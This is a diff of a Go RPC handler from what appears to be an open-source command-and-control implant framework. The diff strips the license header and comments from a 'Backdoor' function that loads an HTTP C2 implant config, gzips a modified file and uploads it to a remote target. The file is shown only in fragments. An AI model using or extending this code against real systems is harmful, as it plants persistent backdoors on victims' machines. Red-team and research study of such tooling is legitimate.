@@ -1,22 +1,5 @@
 package rpc
 
-/*
-	Phantom Implant Framework
-	Copyright (C) 2021  Bishop Fox
-
-	This program is free software: you can redistribute it and/or modify
-	it under the terms of the GNU General Public License as published by
-	the Free Software Foundation, either version 3 of the License, or
-	(at your option) any later version.
-
-	This program is distributed in the hope that it will be useful,
-	but WITHOUT ANY WARRANTY; without even the implied warranty of
-	MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
-	GNU General Public License for more details.
-
-	You should have received a copy of the GNU General Public License
-	along with this program.  If not, see <https://www.gnu.org/licenses/>.
-*/
 
 import (
 	"context"
@@ -37,7 +20,6 @@ import (
 	"google.golang.org/grpc/status"
 )
 
-// Backdoor - Inject a phantom payload in a file on the remote system
 func (rpc *Server) Backdoor(ctx context.Context, req *clientpb.BackdoorReq) (*clientpb.Backdoor, error) {
 	resp := &clientpb.Backdoor{}
 	if req == nil || req.Request == nil {
@@ -107,7 +89,6 @@ func (rpc *Server) Backdoor(ctx context.Context, req *clientpb.BackdoorReq) (*cl
 		return nil, rpcError(err)
 	}
 
-	// retrieve http c2 implant config
 	httpC2Config, err := db.LoadHTTPC2ConfigByName(p.Config.HTTPC2ConfigName)
 	if err != nil {
 		return nil, rpcError(err)
@@ -129,7 +110,6 @@ func (rpc *Server) Backdoor(ctx context.Context, req *clientpb.BackdoorReq) (*cl
 		return nil, rpcError(err)
 	}
 	uploadGzip, _ := new(encoders.Gzip).Encode(newFile)
-	// upload to remote target
 	upload, err := rpc.Upload(context.Background(), &phantompb.UploadReq{
 		Encoder: "gzip",
 		Data:    uploadGzip,
